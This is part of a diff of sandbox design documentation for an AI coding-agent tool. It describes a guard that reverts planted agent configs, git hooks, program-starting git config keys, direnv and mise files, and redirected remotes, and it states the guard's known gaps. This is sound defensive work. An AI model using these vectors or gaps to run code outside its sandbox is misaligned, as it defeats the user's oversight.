+  directories, which the contained profile denies; a `.git/hooks` the mandatory denies cover is
+  skipped too, except on Linux while it does not exist yet (bubblewrap can deny only existing
+  paths). Within that: agent and hook configuration in the workspace: `.claude/settings.json`,
+  `.claude/settings.local.json`, `.claude/hooks/`, `.codex/`, `.cursor/{mcp,hooks,cli,environment}.json`,
+  `.cursor/hooks/`, `.gemini/settings.json`, `.qwen/settings.json`, `.copse/hooks.json` and
+  `.copse/worktree-preparation.json`; and the shell hooks that run on `cd` in the user's own
+  terminal, outside any sandbox: direnv's `.envrc` and mise's `mise.toml`, `.mise.toml`,
+  `mise.local.toml`, `.mise.local.toml`, `.config/mise.toml`, `.config/mise/config.toml`,
+  `.config/mise/config.local.toml`, `mise/config.toml`, `.mise/config.toml` and the `conf.d/`
+  directories beside them (a previously trusted file can be rewritten), plus the files an existing
+  `.envrc` loads with `dotenv`, `dotenv_if_exists`, `source_env` or `source_env_if_exists`
+  (default `.env`), because direnv approves only `.envrc` itself. Git administration the command
+  can write: `config` and `config.worktree` of the checkout's git directory, each
+  `worktrees/*/config.worktree`, submodule `config` files and `hooks/` under `modules/`, a linked
+  worktree's `.git` pointer file, any file the config includes from inside the workspace, and the
+  directory `core.hooksPath` names when it is inside the workspace. So is the git administration of every
+  submodule the index lists that is checked out with its own `.git` (an embedded `.git` directory,
+  or the directory a `.git` file names), because a plain `git status` in the parent runs a status in
+  each one with that submodule's own config. `worktrees/` and `modules/` symlink entries are
+  guarded themselves. An existing submodule `.git` pointer or symlink is guarded along with its
+  canonical administration target; a new pointer or symlink is reverted. Includes are followed recursively,
+  including conditional includes and canonical targets behind existing links. A read-only outside
+  include is inspected too when it can lead back to writable workspace config; only paths the
+  command's write policy allows are guarded or restored. Before admission, an unreadable include,
+  a cycle, more than ten include levels, more than 128 config files or more than 16 MiB of config
+  bytes refuses the contained command rather than silently leaving part of the graph unguarded.
+  Included `core.worktree` or `core.bare` overrides, and relative hook paths whose checkout cannot
+  be resolved from administration metadata, also refuse admission. Every directory between the
+  workspace and a guarded path is
+  recorded too, so a planted symlink counts as a change. Every name in a guarded directory is
+  listed; past 20,000 entries the directory counts as changed and is rebuilt from the baseline.
+- **When it is checked.** The snapshot is taken before the command starts and compared when it
+  closes. Overlapping contained commands in one workspace share a baseline, and an unsandboxed agent
+  command first checks every workspace that still has a contained command running, so a background
+  task cannot leave a change for an agent command Copse launches outside the sandbox to pick up.
+  Nothing watches the files while a contained command runs: the user's own tools (an IDE's git
+  integration running `git status`, direnv or mise on `cd` in a terminal) run whatever a running
+  task has planted until the task ends or Copse launches something unsandboxed.
+- **What is reverted.** Any change to agent or hook configuration is reverted: an edit is restored, a
+  new file or directory is removed, a redirected parent is replaced. A guarded directory that
+  appears empty, or holding only `*.sample` hooks as `git init` leaves them, is no change. Git
+  config is compared through git's own parser (`git config --file - --no-includes --null --list`),
+  and a change is reverted only when an entry that can start a program was added, changed or
+  removed. That is an allowlist
+  ([`git-config-policy.ts`](../src/main/project-sandbox/git-config-policy.ts)): upstream tracking,
+  remote refspecs, the URLs of a remote the command adds (`git remote add`), `submodule.*` (built-in
+  update modes only), `user.name`/`user.email`, the exact `git lfs install` filter and inert sections
+  such as `branch`, `color` and `gc` stay; everything else, including `core.fsmonitor`,
+  `core.hooksPath`, `core.sshCommand`, `core.pager`, `core.worktree`, `alias.*`, filter/diff/merge
+  drivers, credential helpers, `include*` and keys git adds in future, is reverted. So is any change
+  to where an existing remote points: `remote.<name>.url` and `pushurl` of a remote that was already
+  configured (set, removed or renamed), `remote.pushDefault`, and `url.*.insteadOf` /
+  `pushInsteadOf`, because scoped network access derives the allowed host from the remote URL and a
+  later approved `git push origin` would otherwise send the workspace to the new host. Only the
+  changed keys are put back, edited by git in a private temp file, so everything else in the file
+  stays; the whole file is restored only when that edit cannot be made or git cannot parse one
+  side. A `.git` directory replaced by a gitdir pointer is removed, not recreated empty, because git
+  would then search parent directories.
+- **How it is reverted.** The revert runs in the sandbox fs worker under the workspace's own write
+  policy ([`workspace-integrity-restore.ts`](../src/main/project-sandbox/workspace-integrity-restore.ts)),
+  so whatever a still-running contained process does to the paths in between, the revert cannot
+  reach further than that process could. Each step also re-checks with `lstat` that every directory
+  above its path is a real directory, skips anything below a step that failed, and writes through an
+  exclusively created temp file with an unpredictable name.
+- **When a revert fails.** The change stays a difference from the baseline instead of becoming it:
+  every later check tries again, the guard outlives the command, and an unsandboxed agent command
+  whose working directory overlaps that workspace is refused with an error naming the paths until
+  the change is undone (or Copse restarts). Copse's own host-side git (its git tools, worktree
+  setup) is not blocked.
+- **How it is reported.** The command's result gets a note naming each path and git key and telling
+  the model to ask the user. A `decision` line with `kind: "workspace-integrity"`, `actor: "system"`
+  records paths and keys, never config values.
+
+Limits: the check cannot tell who made a change, so an edit the user makes outside Copse to a guarded
+file the command could also write, while a contained command runs in that workspace (a long
+foreground command or a background task), is reverted when it ends or an unsandboxed command
+starts; for git config only the program-starting keys are put back. Copse's own host-side writes
+during a contained run count the same way, but the keys it writes (`extensions.worktreeConfig`,
+`branch.*`) are inert. A nested `.envrc` or mise file in a subdirectory is not guarded. Files that
+run only when the user runs the project itself (`package.json` scripts, `conftest.py`,
+`.cargo/config.toml`, `.bundle/config`) are workspace code, not configuration, and are not guarded:
+they run when the project's own build or tests run, which stay contained. Instruction-only
+directories (rules, skills) start no program and are often written on request, so they are not
+guarded either.
+
 For each `node` on `PATH` the sandbox re-allows the binary and the directory holding it. It
 re-allows the directory above `bin` only when that looks like a version install (nvm's
 `versions/node/vX.Y.Z`, a Homebrew Cellar keg): it must hold `lib/node_modules`, must not be home or
@@ -1704,7 +2169,8 @@ shim mode) get only the shim directory, so their `node` fails contained and offe
 
 It also re-allows, read-only and only when the directory exists, the installed package-manager and
 interpreter caches: Corepack's cache (`$COREPACK_HOME`, else `${XDG_CACHE_HOME:-~/.cache}/node/corepack`,
-plus `~/Library/Caches/node/corepack` on macOS), `~/.bun/bin`, `~/.pyenv/versions`, and
+plus `~/Library/Caches/node/corepack` on macOS), fnm's `node-versions` and `aliases` (under `$FNM_DIR`, else
+`${XDG_DATA_HOME:-~/.local/share}/fnm`, plus `~/Library/Application Support/fnm` on macOS), `~/.bun/bin`, `~/.pyenv/versions`, and
 `~/.local/share/uv/python`. A Corepack-pinned pnpm or yarn, `bun test`, and a uv or pyenv `.venv`
 whose `bin/python` links into those installs therefore start contained instead of failing and
 offering to run outside. None of these roots is writable (a writable shim on `PATH` would run later
